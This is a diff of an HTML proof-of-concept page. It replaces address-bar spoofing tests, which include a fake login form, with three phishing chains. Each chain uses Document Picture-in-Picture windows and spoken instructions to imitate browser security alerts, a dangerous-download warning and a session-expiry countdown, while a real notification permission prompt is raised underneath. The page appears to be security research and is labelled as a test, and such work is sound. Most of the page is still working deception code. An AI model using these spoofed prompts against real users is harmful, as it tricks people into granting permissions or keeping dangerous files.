@@ -2,83 +2,174 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>V1: Fragment Race During Load</title>
+<title>V3: PiP + Speech Phishing Chain</title>
 <style>
 body{font-family:monospace;background:#111;color:#0f0;padding:20px}
-#log{white-space:pre-wrap;border:1px solid #0f0;padding:10px;height:400px;overflow-y:auto}
-button{background:#0f0;color:#111;border:none;padding:8px 16px;cursor:pointer;margin:4px;font-family:monospace}
+#log{white-space:pre-wrap;border:1px solid #0f0;padding:10px;height:200px;overflow-y:auto}
+button{background:#0f0;color:#111;border:none;padding:12px 24px;cursor:pointer;margin:8px;font-family:monospace;font-size:14px}
+.result{color:#ff0}
 </style>
 </head>
 <body>
-<h3>V1: Fragment Race - Address Bar Spoof</h3>
-<button onclick="test1()">Test 1: window.open + immediate hash</button>
-<button onclick="test2()">Test 2: about:blank → fragment → navigate</button>
-<button onclick="test3()">Test 3: Rapid fragment cycling</button>
-<button onclick="test4()">Test 4: HTTP 204 + fragment</button>
+<h3>V3: PiP + SpeechSynthesis Phishing Chain</h3>
+<p>Chains: PiP fake prompt + audio instruction + real permission prompt underneath</p>
+
+<button onclick="chain1()">Chain 1: PiP + Speech + Notification Prompt</button>
+<button onclick="chain2()">Chain 2: PiP Fake Download Warning + Speech</button>
+<button onclick="chain3()">Chain 3: PiP Session Expire + Speech Urgency</button>
 <div id="log"></div>
+
 <script>
-function log(msg){
-  const el=document.getElementById('log');
-  el.textContent+=`[${new Date().toISOString().slice(11,23)}] ${msg}\n`;
-  el.scrollTop=el.scrollHeight;
+function log(msg,cls){
+  const el=document.getElementById('log'),s=document.createElement('span');
+  if(cls)s.className=cls;
+  s.textContent=`[${new Date().toISOString().slice(11,23)}] ${msg}\n`;
+  el.appendChild(s);el.scrollTop=el.scrollHeight;
 }
 
-function test1(){
-  log('--- window.open + immediate hash ---');
-  const win=window.open('https://httpbin.org/delay/5');
-  log('Opened slow URL');
-  setTimeout(()=>{try{win.location.hash='#attacker-fragment';log('Hash set (100ms)');}catch(e){log('Blocked: '+e.message);}},100);
-  setTimeout(()=>{try{win.location.hash='#second';log('Hash set (500ms)');}catch(e){log('Blocked: '+e.message);}},500);
-  setTimeout(()=>{try{log('Location: '+win.location.href);}catch(e){log('Cross-origin: '+e.message);}},1000);
+function speak(text){
+  const u=new SpeechSynthesisUtterance(text);
+  u.rate=0.9;u.pitch=1.0;
+  speechSynthesis.speak(u);
+  return u;
 }
 
-function test2(){
-  log('--- about:blank → content → navigate ---');
-  const win=window.open('about:blank');
-  win.document.write('<h1>Attacker content</h1><p>Check address bar</p>');
-  win.location.hash='#spoofed';
-  log('Wrote content + hash on about:blank: '+win.location.href);
-  setTimeout(()=>{
-    try{win.location.href='https://example.com/#our-fragment';log('Navigated to example.com');}catch(e){log('Error: '+e.message);}
-  },500);
-  setTimeout(()=>{
-    try{log('After 2s: '+win.location.href);log('Title: '+win.document.title);}catch(e){log('Cross-origin: '+e.message);}
-  },2000);
+// Chain 1: PiP fake security alert + speech "click allow" + real notification prompt
+async function chain1(){
+  log('--- Chain 1: PiP + Speech + Real Prompt ---');
+  if(!('documentPictureInPicture' in window)){log('Not supported');return;}
+  speechSynthesis.cancel();
+
+  try{
+    const pip=await documentPictureInPicture.requestWindow({width:420,height:280,disallowReturnToOpener:true});
+    pip.document.write(`<!DOCTYPE html><html><head><style>
+      body{margin:0;font-family:system-ui;background:#fff;padding:24px}
+      .shield{font-size:48px;text-align:center;margin-bottom:12px}
+      h2{text-align:center;font-weight:500;margin-bottom:8px}
+      p{text-align:center;color:#666;font-size:14px;line-height:1.5}
+      .btn{display:block;width:100%;background:#1a73e8;color:#fff;border:none;padding:12px;border-radius:4px;font-size:15px;cursor:pointer;margin-top:16px}
+      .note{background:#ffe0e0;padding:4px;font-size:10px;color:#900;text-align:center;margin-bottom:12px;border-radius:4px}
+    </style></head><body>
+    <div class="note">PoC TEST — NOT REAL</div>
+    <div class="shield">&#x1f6e1;</div>
+    <h2>Security Verification Required</h2>
+    <p>To continue using this site securely, please click "Allow" on the notification that appears.</p>
+    <p style="font-size:12px;color:#999">This helps us verify you are not a robot.</p>
+    <button class="btn">I Understand</button>
+    </body></html>`);
+    pip.document.close();
+    log('PiP security alert opened');
+
+    // Speech instructs user
+    setTimeout(()=>{
+      speak('Security verification required. Please click Allow on the notification prompt to continue.');
+      log('Speech playing: "click Allow..."');
+    },1000);
+
+    // Trigger real notification prompt
+    setTimeout(()=>{
+      log('Triggering real notification permission...');
+      Notification.requestPermission().then(r=>{
+        log('Notification result: '+r,r==='granted'?'result':'');
+        if(r==='granted')log('!! NOTIFICATION GRANTED via social engineering chain !!','result');
+      });
+    },3000);
+
+  }catch(e){log('Error: '+e.message);}
 }
 
-function test3(){
-  log('--- Rapid fragment cycling ---');
-  const win=window.open('about:blank');
-  win.document.write('<h1>Base document</h1>');
-  let count=0;
-  const iv=setInterval(()=>{
-    try{
-      win.location.hash='#cycle-'+count;count++;
-      if(count>50){clearInterval(iv);log('50 rapid hash changes done');log('Final: '+win.location.href);
-        setTimeout(()=>{win.location.href='https://example.com/';log('Cross-doc nav after hash flood');},10);
-      }
-    }catch(e){clearInterval(iv);log('Blocked at '+count+': '+e.message);}
-  },1);
+// Chain 2: PiP fake download warning + speech
+async function chain2(){
+  log('--- Chain 2: Fake Download Warning + Speech ---');
+  if(!('documentPictureInPicture' in window)){log('Not supported');return;}
+  speechSynthesis.cancel();
+
+  try{
+    const pip=await documentPictureInPicture.requestWindow({width:440,height:300,disallowReturnToOpener:true});
+    pip.document.write(`<!DOCTYPE html><html><head><style>
+      body{margin:0;font-family:system-ui;background:#fff;padding:24px}
+      .warn{background:#fce8e6;border-radius:8px;padding:16px;margin-bottom:16px}
+      .icon{color:#d93025;font-size:32px;margin-bottom:8px}
+      h3{color:#d93025;margin:0 0 8px}
+      p{color:#666;font-size:14px;margin:4px 0}
+      .file{background:#f8f9fa;border:1px solid #dadce0;border-radius:4px;padding:12px;margin:12px 0;font-family:monospace;font-size:13px}
+      .btns{display:flex;gap:8px;margin-top:16px}
+      .btns button{flex:1;padding:10px;border-radius:4px;cursor:pointer;font-size:14px}
+      .keep{background:#1a73e8;color:#fff;border:none}
+      .discard{background:#fff;color:#d93025;border:1px solid #d93025}
+      .note{background:#ffe0e0;padding:4px;font-size:10px;color:#900;text-align:center;margin-bottom:8px;border-radius:4px}
+    </style></head><body>
+    <div class="note">PoC TEST</div>
+    <div class="warn">
+      <div class="icon">&#9888;</div>
+      <h3>Dangerous file blocked</h3>
+      <p>Chrome blocked this download because it may be harmful.</p>
+    </div>
+    <div class="file">invoice_2026_december.pdf.exe</div>
+    <p>This file was downloaded from a suspicious source.</p>
+    <div class="btns">
+      <button class="discard">Discard</button>
+      <button class="keep" onclick="document.title='KEPT_FILE'">Keep anyway</button>
+    </div>
+    </body></html>`);
+    pip.document.close();
+    log('PiP fake download warning opened');
+
+    speak('Warning. A dangerous file has been blocked. If you intended to download this file, click Keep Anyway.');
+    log('Speech: download warning narration');
+
+  }catch(e){log('Error: '+e.message);}
 }
 
-function test4(){
-  log('--- HTTP 204 + fragment (needs server.py on :9204) ---');
-  const win=window.open('about:blank');
-  win.document.write('<h1 style="color:green">Secure Login - example.com</h1><form><input placeholder="Username"><br><input type="password" placeholder="Password"><br><button type="button">Log In</button></form><p style="color:gray;font-size:11px">[TEST - not real]</p>');
-  win.document.close();
-  log('Fake login written');
-  setTimeout(()=>{win.location.href='http://localhost:9204/204';log('Navigated to 204');},500);
-  setTimeout(()=>{
-    try{
-      log('After 204 - location: '+win.location.href);
-      log('Content still there: '+(win.document.body.innerHTML.includes('Secure Login')));
-      if(win.document.body.innerHTML.includes('Secure Login'))log('!! Attacker content persists after 204 !!');
-    }catch(e){log('Error: '+e.message);}
-  },2000);
-  setTimeout(()=>{try{win.location.hash='#/account/login';log('Fragment added: '+win.location.href);}catch(e){log('Fragment blocked: '+e.message);}},3000);
+// Chain 3: Fake session expiry with urgency
+async function chain3(){
+  log('--- Chain 3: Session Expire + Urgency ---');
+  if(!('documentPictureInPicture' in window)){log('Not supported');return;}
+  speechSynthesis.cancel();
+
+  try{
+    const pip=await documentPictureInPicture.requestWindow({width:380,height:320,disallowReturnToOpener:true});
+
+    let seconds=30;
+    pip.document.write(`<!DOCTYPE html><html><head><style>
+      body{margin:0;font-family:system-ui;background:#fff;padding:24px;text-align:center}
+      .timer{font-size:48px;font-weight:700;color:#d93025;margin:16px 0}
+      .btn{background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:4px;font-size:15px;cursor:pointer;margin-top:12px}
+      .note{background:#ffe0e0;padding:4px;font-size:10px;color:#900;margin-bottom:12px;border-radius:4px}
+    </style></head><body>
+    <div class="note">PoC TEST</div>
+    <p style="font-size:14px;color:#666">&#x1f512; Secure Session</p>
+    <h2 style="font-weight:400">Your session is expiring</h2>
+    <div class="timer" id="timer">0:30</div>
+    <p style="color:#666">Click below to extend your session</p>
+    <button class="btn" onclick="document.title='SESSION_EXTENDED'">Stay Signed In</button>
+    <p style="color:#999;font-size:12px;margin-top:12px">You will be signed out when the timer reaches zero</p>
+    <script>
+    var s=${seconds};
+    setInterval(function(){
+      s--;if(s<0)s=0;
+      var m=Math.floor(s/60),sec=s%60;
+      document.getElementById('timer').textContent=m+':'+(sec<10?'0':'')+sec;
+      if(s<=10)document.getElementById('timer').style.color='#b71c1c';
+    },1000);
+    <\/script>
+    </body></html>`);
+    pip.document.close();
+    log('PiP session expiry timer opened (30s countdown)');
+
+    speak('Your session will expire in 30 seconds. Click Stay Signed In to continue.');
+    log('Speech: session urgency');
+
+    // Second speech at 15 seconds
+    setTimeout(()=>{
+      speak('15 seconds remaining. You will be signed out.');
+    },15000);
+
+  }catch(e){log('Error: '+e.message);}
 }
 
-log('Loaded. Allow popups.');
+log('Loaded. Requires Chrome 116+ with Document PiP.');
+log('API: '+('documentPictureInPicture' in window?'SUPPORTED':'NOT SUPPORTED'));
 </script>
 </body>
 </html>
